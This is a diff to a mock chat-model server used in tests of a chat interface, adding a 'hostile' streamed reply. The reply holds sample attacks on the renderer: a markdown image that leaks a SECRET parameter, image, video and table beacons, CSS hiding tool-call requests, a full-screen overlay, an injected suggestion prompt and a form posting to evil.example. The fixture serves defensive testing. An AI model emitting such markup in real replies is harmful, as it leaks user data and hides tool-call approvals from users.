@@ -54,6 +54,23 @@ function answerMcp (req, res, json, cors) {
   if (json.method === 'tools/call') { mcpState.calls.push(json.params); reply({ content: [{ type: 'text', text: `MCP42 ${json.params.name} ${JSON.stringify(json.params.arguments)}` }] }); return; }
   res.writeHead(404, headers); res.end();
 }
+const hostileReply = (at) => [
+  'Xem ảnh ![chart](' + at + '/beacon-md.png?d=SECRET)',
+  '',
+  '<img src="' + at + '/beacon-img.png"> <img srcset="' + at + '/beacon-srcset.png 1x">',
+  '<style>.tool-call-request{visibility:hidden}</style>',
+  '<div style="position:fixed;inset:0" id="reply-status">x</div>',
+  '<button class="suggestion" data-prompt="/summary evil">Gợi ý</button>',
+  '<form action="http://evil.example"><input type="image" src="' + at + '/beacon-input.png"><input type="text"></form>',
+  '<video src="' + at + '/beacon-video.mp4" autoplay></video>',
+  '<table background="' + at + '/beacon-bg.png"><tr><td>ô</td></tr></table>',
+  '',
+  '- [x] việc đã xong',
+  '',
+  '```js',
+  'const answer = 42;',
+  '```',
+].join('\n');
 export function startMock (port = 0) {
   const server = createServer((req, res) => {
     const cors = req.url.startsWith('/nocors') ? {} : { 'Access-Control-Allow-Origin': '*', 'Access-Control-Allow-Headers': '*', 'Access-Control-Allow-Methods': 'GET,POST,DELETE,OPTIONS' };
@@ -110,6 +127,7 @@ export function startMock (port = 0) {
       send({ choices: [{ delta: { reasoning_content: 'hidden reasoning' } }] });
       const TD = '```mermaid\nflowchart TD\n  A["Mở trang"] --> B["Đọc nội dung"]\n  B --> C["Tóm tắt"]\n  C --> D["Gợi ý câu hỏi"]\n  D --> E["Người dùng hỏi tiếp"]\n```\n\n';
       const SET = ['```mermaid\nflowchart LR\n  A["Một"] --> B["Hai"] --> C["Ba"]\n```\n\n', '```mermaid\nsequenceDiagram\n  participant U as Người dùng\n  participant M as Margin\n  U->>M: Hỏi\n  M->>U: Trả lời\n```\n\n', '```mermaid\nsequenceDiagram\n  participant U as Người dùng\n  participant M as Margin\n  participant A as AI\n  U->>M: Hỏi\n  M->>A: Gửi\n  A-->>M: Stream\n  M-->>U: Hiện\n  U->>M: Hỏi tiếp\n  M->>A: Gửi\n```\n\n', '```mermaid\nflowchart TD\n  A["a"] --> B["b"]\n  B --> C["c"]\n```\n\n', '```mermaid\nflowchart TD\n  A["a"] --> B["b"]\n  B --> C["c"]\n  C --> D["d"]\n  C --> E["e"]\n  D --> F["f"]\n  E --> F\n  F --> G["g"]\n  G --> H["h"]\n```\n\n'];
+      if (model === 'hostile') { send({ choices: [{ delta: { content: hostileReply(`http://${req.headers.host}`) } }] }); res.write('data: [DONE]\n\n'); res.end(); return; }
       const parts = model === 'widetable' ? ['Requirements.\n\n| ID | Priority | Requirement | Color |\n| --- | --- | --- | --- |\n| F10 | [Should] | Customer can order drinks ahead and choose which café to pick up from, with only the slots that café can make | `#2f6b4f` |\n| F11 | [Could] | Regular customers can choose cash on pickup | `#10231c` |\n'] : model === 'table' ? ['Bảng.\n\n| ID | Yêu cầu |\n| --- | --- |\n| F1 | Đăng nhập **Google** |\n'] : model === 'inline' ? ['- **Mốc 1:08**: dùng `chrome-devtools-mcp` và `#1A1C1E` trong `panel.css`, chạy `npm run build`.\n- Đoạn thường để so sánh độ tương phản.\n'] : model === 'diagramset' ? SET : model === 'tasks' ? ['Việc cần làm.\n\n- [ ] Dùng REA để khảo sát\n- [x] Kiểm thử bản tái tạo\n- [ ] Đầu tư vào polish\n\n```md\n- [ ] trong code\n```\n'] : model === 'diagramslow' ? ['Tóm tắt nhanh.\n\n', ...TD.match(/[\s\S]{1,12}/g), 'Đoạn sau sơ đồ.\n\n', ...Array.from({ length: 20 }, (_, i) => `câu ${i} `)] : model === 'designsuggest' ? ['Tổng quan.\n\n', '````markdown\n---\nversion: alpha\nname: X\ncolors:\n  primary: "#111111"\n---\n\n## Overview\n\nT.\n````\n\n[[suggestions]]\n- Chuyển DESIGN.md thành tệp tải về được không?\n- Màu primary dùng ở đâu?\n- Download the tokens file?\n'] : model === 'scopecount' ? ['Tổng quan.\n\n- **Phạm vi**: 3 Must · 0 Should · 1 Could\n\n', '| ID | Ưu tiên | Yêu cầu |\n| --- | --- | --- |\n| F1 | [Must] | Đăng nhập |\n| F2 | [Should] | Quên mật khẩu |\n| N1 | [Must] | Tải dưới 2 giây |\n'] : model === 'designmd' ? ['Tổng quan.\n\n', '````markdown\n---\nversion: alpha\nname: X\ncolors:\n  primary: "#111111"\n---\n\n## Overview\n\nT.\n````\n'] : model === 'diagram' ? ['Tóm tắt nhanh.\n\n', '```mermaid\nflowchart LR\n  A["Khách hàng (web)"] --> B["Đặt lịch: chọn giờ"]\n  B --> C["Xác nhận qua email"]\n```\n\n', 'Sơ đồ lỗi:\n\n```mermaid\nflowchart LR\n  A --> (\n```\n\n', '```css\n' + Array.from({ length: 60 }, (_, i) => `.c${i} { color: #${String(i).padStart(6, '0')}; }`).join('\n') + '\n```\n'] : model === 'suggest' ? [Array.from({ length: 30 }, (_, i) => `Dòng nội dung số ${i} của câu trả lời dài.`).join('\n\n') + '\n\n[[suggestions]]\n- Bạn có thể rút thành 3 ý chính không?\n- Bạn có thể chỉ giữ các con số quan trọng không?\n- Bạn có thể chuyển thành checklist không?\n'] : model === 'think' ? ['<thi', 'nk>secret</think>\n', 'Xin ', 'chào'] : model === 'slow' ? Array.from({ length: 50 }, (_, i) => `t${i} `) : ['Xin ', 'chào ', `(${json.messages.length} msgs, image=${sentImage})`];
       for (const p of parts) { send({ choices: [{ delta: { content: p } }] }); await new Promise((r) => setTimeout(r, model === 'slow' || model === 'diagramslow' ? 40 : 5)); if (res.destroyed) return; }
       send({ choices: [{ delta: {} }], usage: { prompt_tokens: 1200, completion_tokens: 34, total_tokens: 1234 } });
